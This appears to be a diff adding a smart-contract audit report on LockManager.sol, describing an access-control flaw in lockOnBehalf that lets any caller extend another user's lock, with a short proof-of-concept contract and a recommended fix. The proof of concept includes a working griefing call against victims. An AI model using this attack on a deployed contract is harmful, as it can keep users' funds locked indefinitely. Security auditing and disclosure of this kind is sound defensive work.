@@ -1,0 +1,106 @@
+# Access Control Audit Report for LockManager.sol
+
+## Vulnerability Found
+
+### 1. Function `lockOnBehalf` - Unauthorized Lock Extension
+
+**Location:** Function `lockOnBehalf` (approximately lines 1015-1030)
+
+**Issue:** The `lockOnBehalf` function allows any external caller to lock tokens on behalf of another user without requiring authorization from the recipient. This enables an attacker to extend a victim's unlock time, effectively preventing them from unlocking their existing locked tokens.
+
+**Root Cause Analysis:**
+
+In `lockOnBehalf`:
+```solidity
+function lockOnBehalf(
+    address _tokenContract,
+    uint256 _quantity,
+    address _onBehalfOf
+) external payable notPaused onlyActiveToken(_tokenContract) onlyConfiguredToken(_tokenContract) nonReentrant {
+    address tokenOwner = msg.sender;
+    address lockRecipient = msg.sender;
+    if (_onBehalfOf != address(0)) {
+        lockRecipient = _onBehalfOf;  // Anyone can set lockRecipient to any address
+    }
+    _lock(_tokenContract, _quantity, tokenOwner, lockRecipient);
+}
+```
+
+In `_lock`, the victim's unlock time is unconditionally updated:
+```solidity
+lockedToken.unlockTime = uint32(block.timestamp) + uint32(_lockDuration);
+```
+
+And the victim's player settings are modified:
+```solidity
+playerSettings[_lockRecipient].lockDuration = _lockDuration;
+```
+
+**Proof of Concept:**
+
+```solidity
+// SPDX-License-Identifier: UNLICENSED
+pragma solidity ^0.8.25;
+
+// PoC for lockOnBehalf access control vulnerability
+
+contract PoC {
+    LockManager lockManager;
+    address victim = 0xVictim;
+    address attacker = 0xAttacker;
+    
+    function exploit() external payable {
+        // Step 1: Victim locks 10 ETH with 1 week lock duration
+        // Victim calls: lockManager.lock{value: 10 ether}(address(0), 10 ether)
+        // Victim's unlockTime = block.timestamp + 1 week
+        
+        // Step 2: After 6 days, victim's unlock is 1 day away
+        
+        // Step 3: Attacker locks just 1 wei on behalf of victim
+        // This extends victim's unlockTime by another week
+        lockManager.lockOnBehalf{value: 1}(address(0), 1, victim);
+        
+        // Step 4: Victim now cannot unlock their 10 ETH for another week
+        // Victim calls: lockManager.unlock(address(0), 10 ether)
+        // Reverts with TokenStillLockedError()
+        
+        // Step 5: Attacker can repeat this indefinitely before victim's unlock
+        // This effectively permanently locks victim's tokens
+    }
+}
+```
+
+**Impact:**
+- An attacker can permanently lock a victim's tokens by repeatedly calling `lockOnBehalf` with minimal token amounts before the victim's unlock time expires
+- The victim cannot reduce their lock duration via `setLockDuration` due to the `LockDurationReducedError` check
+- The victim's `playerSettings.lockDuration` is modified without consent
+
+**Recommendation:**
+The function should either:
+1. Require authorization from the lock recipient (e.g., via an approval mechanism)
+2. Be restricted to specific authorized contracts only (like `MigrationManager`)
+3. Not update the `unlockTime` if there's an existing lock with a later unlock time
+
+Example fix:
+```solidity
+function lockOnBehalf(
+    address _tokenContract,
+    uint256 _quantity,
+    address _onBehalfOf
+) external payable notPaused onlyActiveToken(_tokenContract) onlyConfiguredToken(_tokenContract) nonReentrant {
+    // Only allow authorized contracts (like MigrationManager) to lock on behalf of others
+    require(
+        msg.sender == address(migrationManager) || _onBehalfOf == address(0) || _onBehalfOf == msg.sender,
+        "Not authorized to lock on behalf"
+    );
+    
+    address tokenOwner = msg.sender;
+    address lockRecipient = _onBehalfOf != address(0) ? _onBehalfOf : msg.sender;
+    
+    _lock(_tokenContract, _quantity, tokenOwner, lockRecipient);
+}
+```
+
+---
+
+**Summary:** Function `lockOnBehalf` has a critical access control issue. Any external address can lock tokens on behalf of another user without authorization, which extends the victim's unlock time and can permanently prevent them from unlocking their existing locked tokens. The function should be restricted to authorized callers only.
